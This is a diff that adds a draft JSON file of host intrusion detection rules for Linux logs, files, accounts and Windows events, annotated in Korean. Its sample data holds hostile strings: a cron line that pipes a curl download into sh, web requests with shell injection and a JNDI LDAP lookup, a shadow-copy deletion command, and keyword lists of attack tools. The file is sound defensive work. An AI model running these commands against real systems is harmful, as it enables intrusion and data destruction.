@@ -1,0 +1,1180 @@
+{
+ "format": "portal-os-security-patterns",
+ "v": 1,
+ "version": "0.20261204.1",
+ "status": "초안 — 이 파일을 읽는 엔진은 아직 없다. 형식은 os-security §5-7 컨펌 전이라 바뀔 수 있다",
+ "rules": {
+  "ops": [
+   "eq",
+   "contains",
+   "startsWith",
+   "endsWith",
+   "in",
+   "count"
+  ],
+  "combine": "조건은 모두 맞아야 한다(AND). 한 조건의 values 는 그중 하나(OR). 중첩 · 부정 · 정규식 · 앞뒤 순서는 없다",
+  "count": "같은 groupBy 값에서 windowMin 분 안에 min 번 이상(windowMin 이 없으면 한 번의 점검 안에서)",
+  "limits": {
+   "patterns": 500,
+   "conditionsPerPattern": 6,
+   "valuesPerCondition": 40,
+   "valueLength": 200
+  },
+  "verified": {
+   "ms-learn": "Microsoft 문서 검색 발췌로 번호 · 뜻을 대조함(2026-12-04)",
+   "memory": "일반 지식 — 실제 로그로 대조하지 않음",
+   "design": "포탈이 새로 읽을 값 — 수집기가 아직 없다"
+  }
+ },
+ "fields": {
+  "log.line": "대상 안에서 고정 스크립트가 읽는 로그 한 줄(고정 문자열 비교). Linux: 인증 · 시스템 · 커널 · 등록한 웹 접속 로그",
+  "event.channel / event.id / event.groupSid / event.commandLine": "Windows 이벤트의 채널 · 번호 · 정해 둔 속성",
+  "process.path / process.exeDeleted": "프로세스 목록",
+  "file.path / file.name / file.nonEmpty / file.inWebRoot / file.isNew / file.isNewSuid": "정해 둔 위치의 파일 목록과 기준선 대비",
+  "account.uid / account.name / account.passwordEmpty": "계정 목록(암호 해시는 읽지 않는다)",
+  "key.isNew / key.account": "접속 키의 공개 지문과 기준선 대비",
+  "autostart.command": "cron · systemd · 시작 프로그램의 명령 글"
+ },
+ "notPatterns": [
+  {
+   "what": "실패가 몰린 뒤 같은 출발지의 성공(Linux · Windows 4625 → 4624)",
+   "why": "앞뒤 순서는 여섯 연산으로 적을 수 없다 — 프로그램의 조합 규칙표(§5-2)에 둔다. 패턴은 앞 사건과 뒤 사건을 따로 센다"
+  },
+  {
+   "what": "sudo 실패 뒤 성공",
+   "why": "같은 이유. 패턴은 P-LOG-0031(실패 몰림)까지만"
+  },
+  {
+   "what": "공개된 침해 주소 · 파일 해시(P-ADDR · P-HASH)",
+   "why": "기본 제공이 아니라 보안 권고에서 만든다 — 자료 꾸러미의 침해 지표가 들어온 뒤"
+  },
+  {
+   "what": "원격 접속 도구 이름",
+   "why": "패턴이 아니라 자료 꾸러미의 이름 목록(names.remoteTools)"
+  }
+ ],
+ "patterns": [
+  {
+   "id": "P-LOG-0001",
+   "name": "root 원격 로그인 성공",
+   "os": "linux",
+   "kind": "log",
+   "severity": "high",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "log.line",
+     "op": "contains",
+     "value": "sshd"
+    },
+    {
+     "field": "log.line",
+     "op": "contains",
+     "value": "Accepted "
+    },
+    {
+     "field": "log.line",
+     "op": "contains",
+     "value": " for root from "
+    }
+   ],
+   "basis": "기본 제공 — os-security §5-2 로그인(root 원격 로그인 성공)",
+   "verified": "memory",
+   "falsePositive": "root 직접 로그인을 운영 절차로 쓰는 서버",
+   "samples": {
+    "hit": [
+     {
+      "log.line": "Dec  3 22:41:07 kr-web-01 sshd[20311]: Accepted password for root from 203.0.113.77 port 51234 ssh2"
+     }
+    ],
+    "miss": [
+     {
+      "log.line": "Dec  3 22:41:07 kr-web-01 sshd[20311]: Accepted publickey for deploy from 192.0.2.10 port 51234 ssh2"
+     },
+     {
+      "log.line": "Dec  3 22:41:07 kr-web-01 sshd[20311]: Failed password for root from 203.0.113.77 port 51234 ssh2"
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-LOG-0007",
+   "name": "SSH 실패 몰림",
+   "os": "linux",
+   "kind": "log",
+   "severity": "medium",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "log.line",
+     "op": "contains",
+     "value": "sshd"
+    },
+    {
+     "field": "log.line",
+     "op": "contains",
+     "values": [
+      "Failed password for ",
+      "Invalid user "
+     ]
+    }
+   ],
+   "count": {
+    "min": 100,
+    "windowMin": 10,
+    "groupBy": "source"
+   },
+   "basis": "기본 제공 — os-security §5-2 로그인(실패가 몰림) · 시안 ⑫",
+   "verified": "memory",
+   "falsePositive": "인터넷에 열린 22번 포트는 늘 걸린다 — 그래서 횟수 조건을 둔다",
+   "samples": {
+    "hit": [
+     {
+      "log.line": "Dec  3 22:40:01 kr-web-01 sshd[20100]: Failed password for invalid user admin from 203.0.113.77 port 4242 ssh2"
+     },
+     {
+      "log.line": "Dec  3 22:40:02 kr-web-01 sshd[20101]: Invalid user oracle from 203.0.113.77 port 4243"
+     }
+    ],
+    "miss": [
+     {
+      "log.line": "Dec  3 22:41:07 kr-web-01 sshd[20311]: Accepted password for deploy from 192.0.2.10 port 51234 ssh2"
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-LOG-0010",
+   "name": "새 계정 생성",
+   "os": "linux",
+   "kind": "log",
+   "severity": "medium",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "log.line",
+     "op": "contains",
+     "value": "new user: name="
+    }
+   ],
+   "basis": "기본 제공 — os-security §5-2 지속성(새 계정)",
+   "verified": "memory",
+   "falsePositive": "꾸러미 설치가 서비스 계정을 만들 때",
+   "samples": {
+    "hit": [
+     {
+      "log.line": "Dec  3 23:02:11 kr-web-01 useradd[21877]: new user: name=svc_backup, UID=1004, GID=1004, home=/home/svc_backup, shell=/bin/bash"
+     }
+    ],
+    "miss": [
+     {
+      "log.line": "Dec  3 23:02:11 kr-web-01 useradd[21877]: new group: name=svc_backup, GID=1004"
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-LOG-0011",
+   "name": "UID 0 계정 생성",
+   "os": "linux",
+   "kind": "log",
+   "severity": "high",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "log.line",
+     "op": "contains",
+     "value": "new user: name="
+    },
+    {
+     "field": "log.line",
+     "op": "contains",
+     "value": "UID=0,"
+    }
+   ],
+   "basis": "기본 제공 — os-security §5-2 지속성(UID 0 추가)",
+   "verified": "memory",
+   "falsePositive": "거의 없다",
+   "samples": {
+    "hit": [
+     {
+      "log.line": "Dec  3 23:02:11 kr-web-01 useradd[21877]: new user: name=sysadm, UID=0, GID=0, home=/root, shell=/bin/bash"
+     }
+    ],
+    "miss": [
+     {
+      "log.line": "Dec  3 23:02:11 kr-web-01 useradd[21877]: new user: name=svc_backup, UID=1004, GID=1004, home=/home/svc_backup, shell=/bin/bash"
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-LOG-0012",
+   "name": "웹 요청에 명령 실행 문자열",
+   "os": "linux",
+   "kind": "log",
+   "severity": "high",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "log.line",
+     "op": "contains",
+     "values": [
+      "${jndi:",
+      "/bin/sh",
+      "/bin/bash",
+      "cmd.exe",
+      "cmd=",
+      "exec=",
+      ";wget ",
+      ";curl ",
+      "wget+http",
+      "curl+http",
+      "wget%20http",
+      "curl%20http",
+      "|sh",
+      "/etc/passwd"
+     ]
+    }
+   ],
+   "basis": "기본 제공 — 시안 ⑫ · 웹 접속 로그",
+   "verified": "memory",
+   "falsePositive": "검색어 · 문서 주소에 같은 글자가 들어간 정상 요청. 응답 코드로 성공을 단정하지 않는다(§5-5)",
+   "needs": "웹 접속 로그 위치가 설정에 등록돼 있어야 읽는다",
+   "samples": {
+    "hit": [
+     {
+      "log.line": "203.0.113.77 - - [03/Dec/2026:18:44:02 +0900] \"GET /cgi-bin/status?x=;/bin/sh+-c+id HTTP/1.1\" 200 512"
+     },
+     {
+      "log.line": "203.0.113.77 - - [03/Dec/2026:18:44:05 +0900] \"GET /?q=${jndi:ldap://203.0.113.77/a} HTTP/1.1\" 404 153"
+     },
+     {
+      "log.line": "198.51.100.24 - - [03/Dec/2026:14:03:11 +0900] \"GET /upload/img.php?cmd=id HTTP/1.1\" 200 54"
+     }
+    ],
+    "miss": [
+     {
+      "log.line": "192.0.2.10 - - [03/Dec/2026:18:44:02 +0900] \"GET /index.html HTTP/1.1\" 200 5120"
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-LOG-0019",
+   "name": "공격 도구 이름",
+   "os": "linux",
+   "kind": "log",
+   "severity": "medium",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "log.line",
+     "op": "contains",
+     "values": [
+      "sqlmap",
+      "Nikto",
+      "Nuclei",
+      "masscan",
+      "zgrab",
+      "DirBuster",
+      "gobuster",
+      "WPScan",
+      "Nmap Scripting Engine"
+     ]
+    }
+   ],
+   "basis": "기본 제공 — 시안 ⑫(알려진 스캐너의 접속 표지)",
+   "verified": "memory",
+   "falsePositive": "사내 취약점 점검 일정. 표지는 쉽게 바꿀 수 있어 못 잡는 쪽이 더 많다",
+   "needs": "웹 접속 로그 위치가 설정에 등록돼 있어야 읽는다",
+   "samples": {
+    "hit": [
+     {
+      "log.line": "203.0.113.77 - - [04/Dec/2026:05:11:20 +0900] \"GET /admin HTTP/1.1\" 404 153 \"-\" \"sqlmap/1.8#stable (https://sqlmap.org)\""
+     }
+    ],
+    "miss": [
+     {
+      "log.line": "192.0.2.10 - - [04/Dec/2026:05:11:20 +0900] \"GET /admin HTTP/1.1\" 200 153 \"-\" \"Mozilla/5.0\""
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-LOG-0031",
+   "name": "sudo 인증 실패 몰림",
+   "os": "linux",
+   "kind": "log",
+   "severity": "medium",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "log.line",
+     "op": "contains",
+     "value": "sudo"
+    },
+    {
+     "field": "log.line",
+     "op": "contains",
+     "value": "authentication failure"
+    }
+   ],
+   "count": {
+    "min": 5,
+    "windowMin": 5,
+    "groupBy": "account"
+   },
+   "basis": "기본 제공 — 시안 ⑫",
+   "verified": "memory",
+   "falsePositive": "암호를 잊은 사용자",
+   "samples": {
+    "hit": [
+     {
+      "log.line": "Dec  3 22:10:03 kr-web-01 sudo: pam_unix(sudo:auth): authentication failure; logname=deploy uid=1001 euid=0 tty=/dev/pts/0 ruser=deploy rhost=  user=deploy"
+     }
+    ],
+    "miss": [
+     {
+      "log.line": "Dec  3 22:10:40 kr-web-01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl status nginx"
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-LOG-0044",
+   "name": "감사 기록 서비스 멈춤",
+   "os": "linux",
+   "kind": "log",
+   "severity": "high",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "log.line",
+     "op": "contains",
+     "values": [
+      "Stopped Security Auditing Service",
+      "Stopped System Logging Service"
+     ]
+    }
+   ],
+   "basis": "기본 제공 — os-security §5-2 흔적 지우기 · 시안 ⑫",
+   "verified": "memory",
+   "falsePositive": "꾸러미 갱신 · 재부팅 때의 정상 재시작(곧바로 Started 가 따라온다)",
+   "samples": {
+    "hit": [
+     {
+      "log.line": "Nov 29 23:38:02 kr-hpc-bm-07 systemd[1]: Stopped Security Auditing Service."
+     }
+    ],
+    "miss": [
+     {
+      "log.line": "Nov 29 23:38:02 kr-hpc-bm-07 systemd[1]: Started Security Auditing Service."
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-LOG-0052",
+   "name": "서명 없는 커널 모듈 적재",
+   "os": "linux",
+   "kind": "log",
+   "severity": "high",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "log.line",
+     "op": "contains",
+     "values": [
+      "module verification failed",
+      "loading out-of-tree module taints kernel"
+     ]
+    }
+   ],
+   "basis": "기본 제공 — 시안 ⑫(꾸러미에 속하지 않은 모듈)",
+   "verified": "memory",
+   "falsePositive": "제조사 드라이버(GPU · 스토리지 · 백업 에이전트)",
+   "samples": {
+    "hit": [
+     {
+      "log.line": "Nov 30 19:03:44 us-etl-11 kernel: nfhook: loading out-of-tree module taints kernel."
+     },
+     {
+      "log.line": "Nov 30 19:03:44 us-etl-11 kernel: nfhook: module verification failed: signature and/or required key missing - tainting kernel"
+     }
+    ],
+    "miss": [
+     {
+      "log.line": "Nov 30 19:03:44 us-etl-11 kernel: nf_conntrack: module loaded"
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-PROC-0001",
+   "name": "지워진 실행 파일로 도는 프로세스",
+   "os": "linux",
+   "kind": "process",
+   "severity": "high",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "process.exeDeleted",
+     "op": "eq",
+     "value": true
+    }
+   ],
+   "basis": "기본 제공 — os-security §5-2 절대 규칙",
+   "verified": "design",
+   "falsePositive": "꾸러미를 갱신한 뒤 다시 시작하지 않은 서비스",
+   "samples": {
+    "hit": [
+     {
+      "process.exeDeleted": true,
+      "process.path": "/tmp/.x/kworkerd"
+     }
+    ],
+    "miss": [
+     {
+      "process.exeDeleted": false,
+      "process.path": "/usr/sbin/sshd"
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-PROC-0014",
+   "name": "임시 폴더에서 도는 프로세스",
+   "os": "linux",
+   "kind": "process",
+   "severity": "high",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "process.path",
+     "op": "startsWith",
+     "values": [
+      "/tmp/",
+      "/dev/shm/",
+      "/var/tmp/"
+     ]
+    }
+   ],
+   "basis": "기본 제공 — os-security §5-2 실행 · 통신 · 시안 ⑭",
+   "verified": "design",
+   "falsePositive": "설치 프로그램 · 일부 배포 도구가 임시 폴더에서 돈다",
+   "samples": {
+    "hit": [
+     {
+      "process.path": "/dev/shm/.cache/run"
+     },
+     {
+      "process.path": "/tmp/kworker"
+     }
+    ],
+    "miss": [
+     {
+      "process.path": "/usr/bin/python3"
+     },
+     {
+      "process.path": "/opt/tmp/app"
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-FILE-0001",
+   "name": "미리 읽기 목록(ld.so.preload)에 값",
+   "os": "linux",
+   "kind": "file",
+   "severity": "high",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "file.path",
+     "op": "eq",
+     "value": "/etc/ld.so.preload"
+    },
+    {
+     "field": "file.nonEmpty",
+     "op": "eq",
+     "value": true
+    }
+   ],
+   "basis": "기본 제공 — os-security §5-2 절대 규칙",
+   "verified": "design",
+   "falsePositive": "일부 성능 · 보안 제품이 정상으로 쓴다",
+   "samples": {
+    "hit": [
+     {
+      "file.path": "/etc/ld.so.preload",
+      "file.nonEmpty": true
+     }
+    ],
+    "miss": [
+     {
+      "file.path": "/etc/ld.so.preload",
+      "file.nonEmpty": false
+     },
+     {
+      "file.path": "/etc/ld.so.conf",
+      "file.nonEmpty": true
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-FILE-0003",
+   "name": "웹 폴더의 새 실행 스크립트",
+   "os": "linux",
+   "kind": "file",
+   "severity": "high",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "file.inWebRoot",
+     "op": "eq",
+     "value": true
+    },
+    {
+     "field": "file.isNew",
+     "op": "eq",
+     "value": true
+    },
+    {
+     "field": "file.name",
+     "op": "endsWith",
+     "values": [
+      ".php",
+      ".phtml",
+      ".jsp",
+      ".jspx",
+      ".asp",
+      ".aspx",
+      ".sh",
+      ".cgi"
+     ]
+    }
+   ],
+   "basis": "기본 제공 — os-security §5-4(웹 폴더의 새 실행 스크립트 · 지난 7일) · 시안 ⑭",
+   "verified": "design",
+   "falsePositive": "정상 배포. 배포 기록과 견줘 본다",
+   "needs": "웹 폴더가 설정에 등록돼 있어야 읽는다",
+   "samples": {
+    "hit": [
+     {
+      "file.inWebRoot": true,
+      "file.isNew": true,
+      "file.name": "up.php"
+     }
+    ],
+    "miss": [
+     {
+      "file.inWebRoot": true,
+      "file.isNew": true,
+      "file.name": "logo.png"
+     },
+     {
+      "file.inWebRoot": false,
+      "file.isNew": true,
+      "file.name": "a.sh"
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-FILE-0004",
+   "name": "새 SUID 실행 파일",
+   "os": "linux",
+   "kind": "file",
+   "severity": "high",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "file.isNewSuid",
+     "op": "eq",
+     "value": true
+    }
+   ],
+   "basis": "기본 제공 — os-security §5-2 변조(새 SUID)",
+   "verified": "design",
+   "falsePositive": "꾸러미 설치 · 갱신. 꾸러미 소속이면 설명됨으로 뺀다",
+   "samples": {
+    "hit": [
+     {
+      "file.isNewSuid": true,
+      "file.path": "/usr/local/bin/.s"
+     }
+    ],
+    "miss": [
+     {
+      "file.isNewSuid": false,
+      "file.path": "/usr/bin/sudo"
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-ACCT-0001",
+   "name": "UID 0 계정이 둘 이상",
+   "os": "linux",
+   "kind": "account",
+   "severity": "high",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "account.uid",
+     "op": "eq",
+     "value": 0
+    }
+   ],
+   "count": {
+    "min": 2,
+    "groupBy": "target"
+   },
+   "basis": "기본 제공 — os-security §5-2 절대 규칙",
+   "verified": "design",
+   "falsePositive": "거의 없다(일부 오래된 설치가 toor 를 둔다)",
+   "samples": {
+    "hit": [
+     {
+      "account.uid": 0,
+      "account.name": "sysadm"
+     }
+    ],
+    "miss": [
+     {
+      "account.uid": 1001,
+      "account.name": "deploy"
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-ACCT-0002",
+   "name": "암호가 비어 있는 계정",
+   "os": "linux",
+   "kind": "account",
+   "severity": "high",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "account.passwordEmpty",
+     "op": "eq",
+     "value": true
+    }
+   ],
+   "basis": "기본 제공 — 설정 점검 계정 영역",
+   "verified": "design",
+   "falsePositive": "거의 없다",
+   "needs": "읽는 값은 ‘비어 있나’ 뿐이다 — 암호 해시는 가져오지 않는다",
+   "samples": {
+    "hit": [
+     {
+      "account.passwordEmpty": true,
+      "account.name": "test"
+     }
+    ],
+    "miss": [
+     {
+      "account.passwordEmpty": false,
+      "account.name": "deploy"
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-KEY-0002",
+   "name": "root 접속 키 추가",
+   "os": "linux",
+   "kind": "key",
+   "severity": "high",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "key.isNew",
+     "op": "eq",
+     "value": true
+    },
+    {
+     "field": "key.account",
+     "op": "eq",
+     "value": "root"
+    }
+   ],
+   "basis": "기본 제공 — os-security §5-2 지속성(접속 키 변경)",
+   "verified": "design",
+   "falsePositive": "키 교체 작업",
+   "needs": "읽는 값은 공개 지문뿐이다 — 키 본문은 가져오지 않는다",
+   "samples": {
+    "hit": [
+     {
+      "key.isNew": true,
+      "key.account": "root"
+     }
+    ],
+    "miss": [
+     {
+      "key.isNew": true,
+      "key.account": "deploy"
+     },
+     {
+      "key.isNew": false,
+      "key.account": "root"
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-CRON-0001",
+   "name": "자동 실행에 ‘내려받아 바로 실행’",
+   "os": "linux",
+   "kind": "autostart",
+   "severity": "high",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "autostart.command",
+     "op": "contains",
+     "values": [
+      "curl ",
+      "wget "
+     ]
+    },
+    {
+     "field": "autostart.command",
+     "op": "contains",
+     "values": [
+      "| sh",
+      "|sh",
+      "| bash",
+      "|bash"
+     ]
+    }
+   ],
+   "basis": "기본 제공 — os-security §5-2 지속성(새 cron · 새 systemd 서비스)",
+   "verified": "design",
+   "falsePositive": "일부 설치 스크립트가 같은 모양을 쓴다",
+   "samples": {
+    "hit": [
+     {
+      "autostart.command": "*/5 * * * * curl -fsSL http://203.0.113.77/a | sh"
+     }
+    ],
+    "miss": [
+     {
+      "autostart.command": "0 3 * * * /usr/bin/curl -fsS https://backup.example/ping"
+     },
+     {
+      "autostart.command": "0 2 * * * /opt/app/run.sh | sh"
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-EVT-0001",
+   "name": "감사 로그 지움",
+   "os": "windows",
+   "kind": "event",
+   "severity": "high",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "event.channel",
+     "op": "eq",
+     "value": "Security"
+    },
+    {
+     "field": "event.id",
+     "op": "eq",
+     "value": 1102
+    }
+   ],
+   "basis": "기본 제공 — os-security §5-2 흔적 지우기",
+   "verified": "ms-learn",
+   "falsePositive": "로그 보관 절차로 사람이 지운 경우",
+   "samples": {
+    "hit": [
+     {
+      "event.channel": "Security",
+      "event.id": 1102
+     }
+    ],
+    "miss": [
+     {
+      "event.channel": "System",
+      "event.id": 1102
+     },
+     {
+      "event.channel": "Security",
+      "event.id": 4624
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-EVT-0002",
+   "name": "감사 정책 변경",
+   "os": "windows",
+   "kind": "event",
+   "severity": "high",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "event.channel",
+     "op": "eq",
+     "value": "Security"
+    },
+    {
+     "field": "event.id",
+     "op": "eq",
+     "value": 4719
+    }
+   ],
+   "basis": "기본 제공 — Microsoft ‘Events to monitor’ 가 높음으로 분류",
+   "verified": "ms-learn",
+   "falsePositive": "그룹 정책 적용",
+   "samples": {
+    "hit": [
+     {
+      "event.channel": "Security",
+      "event.id": 4719
+     }
+    ],
+    "miss": [
+     {
+      "event.channel": "Security",
+      "event.id": 4720
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-EVT-0003",
+   "name": "새 로컬 계정",
+   "os": "windows",
+   "kind": "event",
+   "severity": "medium",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "event.channel",
+     "op": "eq",
+     "value": "Security"
+    },
+    {
+     "field": "event.id",
+     "op": "eq",
+     "value": 4720
+    }
+   ],
+   "basis": "기본 제공 — os-security §5-2 지속성",
+   "verified": "memory",
+   "falsePositive": "정상 계정 발급",
+   "samples": {
+    "hit": [
+     {
+      "event.channel": "Security",
+      "event.id": 4720
+     }
+    ],
+    "miss": [
+     {
+      "event.channel": "Security",
+      "event.id": 4726
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-EVT-0004",
+   "name": "관리자 그룹에 구성원 추가",
+   "os": "windows",
+   "kind": "event",
+   "severity": "high",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "event.channel",
+     "op": "eq",
+     "value": "Security"
+    },
+    {
+     "field": "event.id",
+     "op": "eq",
+     "value": 4732
+    },
+    {
+     "field": "event.groupSid",
+     "op": "eq",
+     "value": "S-1-5-32-544"
+    }
+   ],
+   "basis": "기본 제공 — os-security §5-2 지속성",
+   "verified": "memory",
+   "falsePositive": "정상 권한 부여",
+   "needs": "그룹은 이름이 아니라 SID 로 견준다(이름은 언어마다 다르다)",
+   "samples": {
+    "hit": [
+     {
+      "event.channel": "Security",
+      "event.id": 4732,
+      "event.groupSid": "S-1-5-32-544"
+     }
+    ],
+    "miss": [
+     {
+      "event.channel": "Security",
+      "event.id": 4732,
+      "event.groupSid": "S-1-5-32-555"
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-EVT-0005",
+   "name": "새 서비스 설치",
+   "os": "windows",
+   "kind": "event",
+   "severity": "medium",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "event.id",
+     "op": "in",
+     "values": [
+      7045,
+      4697
+     ]
+    }
+   ],
+   "basis": "기본 제공 — os-security §5-2 지속성",
+   "verified": "ms-learn(4697) · memory(7045)",
+   "falsePositive": "프로그램 설치 · 갱신",
+   "samples": {
+    "hit": [
+     {
+      "event.channel": "System",
+      "event.id": 7045
+     },
+     {
+      "event.channel": "Security",
+      "event.id": 4697
+     }
+    ],
+    "miss": [
+     {
+      "event.channel": "System",
+      "event.id": 7036
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-EVT-0006",
+   "name": "새 예약 작업",
+   "os": "windows",
+   "kind": "event",
+   "severity": "medium",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "event.channel",
+     "op": "eq",
+     "value": "Security"
+    },
+    {
+     "field": "event.id",
+     "op": "eq",
+     "value": 4698
+    }
+   ],
+   "basis": "기본 제공 — os-security §5-2 지속성",
+   "verified": "ms-learn",
+   "falsePositive": "프로그램 설치 · 운영 작업 등록",
+   "needs": "‘기타 개체 액세스 이벤트’ 감사가 켜져 있어야 남는다(기본은 꺼짐일 수 있다)",
+   "samples": {
+    "hit": [
+     {
+      "event.channel": "Security",
+      "event.id": 4698
+     }
+    ],
+    "miss": [
+     {
+      "event.channel": "Security",
+      "event.id": 4699
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-EVT-0007",
+   "name": "백신 실시간 보호 꺼짐",
+   "os": "windows",
+   "kind": "event",
+   "severity": "high",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "event.channel",
+     "op": "eq",
+     "value": "Microsoft-Windows-Windows Defender/Operational"
+    },
+    {
+     "field": "event.id",
+     "op": "in",
+     "values": [
+      5001,
+      5010
+     ]
+    }
+   ],
+   "basis": "기본 제공 — os-security §5-2 방어 끄기",
+   "verified": "ms-learn",
+   "falsePositive": "다른 백신 제품을 쓰는 서버(Defender 가 스스로 물러난다)",
+   "samples": {
+    "hit": [
+     {
+      "event.channel": "Microsoft-Windows-Windows Defender/Operational",
+      "event.id": 5001
+     }
+    ],
+    "miss": [
+     {
+      "event.channel": "Microsoft-Windows-Windows Defender/Operational",
+      "event.id": 5000
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-EVT-0008",
+   "name": "백신이 악성 코드를 찾음",
+   "os": "windows",
+   "kind": "event",
+   "severity": "high",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "event.channel",
+     "op": "eq",
+     "value": "Microsoft-Windows-Windows Defender/Operational"
+    },
+    {
+     "field": "event.id",
+     "op": "eq",
+     "value": 1116
+    }
+   ],
+   "basis": "기본 제공 — os-security §5-2",
+   "verified": "ms-learn",
+   "falsePositive": "시험 파일 · 관리 도구를 악성으로 본 경우",
+   "samples": {
+    "hit": [
+     {
+      "event.channel": "Microsoft-Windows-Windows Defender/Operational",
+      "event.id": 1116
+     }
+    ],
+    "miss": [
+     {
+      "event.channel": "Microsoft-Windows-Windows Defender/Operational",
+      "event.id": 1000
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-EVT-0009",
+   "name": "로그인 실패 몰림",
+   "os": "windows",
+   "kind": "event",
+   "severity": "medium",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "event.channel",
+     "op": "eq",
+     "value": "Security"
+    },
+    {
+     "field": "event.id",
+     "op": "eq",
+     "value": 4625
+    }
+   ],
+   "count": {
+    "min": 100,
+    "windowMin": 10,
+    "groupBy": "source"
+   },
+   "basis": "기본 제공 — os-security §5-2 로그인",
+   "verified": "memory",
+   "falsePositive": "암호가 바뀐 뒤 옛 암호로 계속 붙는 서비스 계정",
+   "samples": {
+    "hit": [
+     {
+      "event.channel": "Security",
+      "event.id": 4625
+     }
+    ],
+    "miss": [
+     {
+      "event.channel": "Security",
+      "event.id": 4624
+     }
+    ]
+   }
+  },
+  {
+   "id": "P-EVT-0010",
+   "name": "그림자 복사본 삭제 명령",
+   "os": "windows",
+   "kind": "event",
+   "severity": "high",
+   "onHit": "확인 필요",
+   "when": [
+    {
+     "field": "event.channel",
+     "op": "eq",
+     "value": "Security"
+    },
+    {
+     "field": "event.id",
+     "op": "eq",
+     "value": 4688
+    },
+    {
+     "field": "event.commandLine",
+     "op": "contains",
+     "values": [
+      "delete shadows",
+      "shadowcopy delete",
+      "resize shadowstorage"
+     ]
+    }
+   ],
+   "basis": "기본 제공 — os-security §5-12 랜섬웨어 조기 징후 · 시안 ⑲",
+   "verified": "ms-learn(4688) · memory(명령 문자열)",
+   "falsePositive": "백업 제품 · 디스크 정리 작업",
+   "needs": "‘프로세스 만들기’ 감사와 명령줄 기록이 켜져 있어야 남는다(기본은 꺼짐) — 꺼진 서버에서는 이 패턴이 아무것도 못 본다",
+   "samples": {
+    "hit": [
+     {
+      "event.channel": "Security",
+      "event.id": 4688,
+      "event.commandLine": "vssadmin.exe delete shadows /all /quiet"
+     }
+    ],
+    "miss": [
+     {
+      "event.channel": "Security",
+      "event.id": 4688,
+      "event.commandLine": "vssadmin.exe list shadows"
+     }
+    ]
+   }
+  }
+ ]
+}
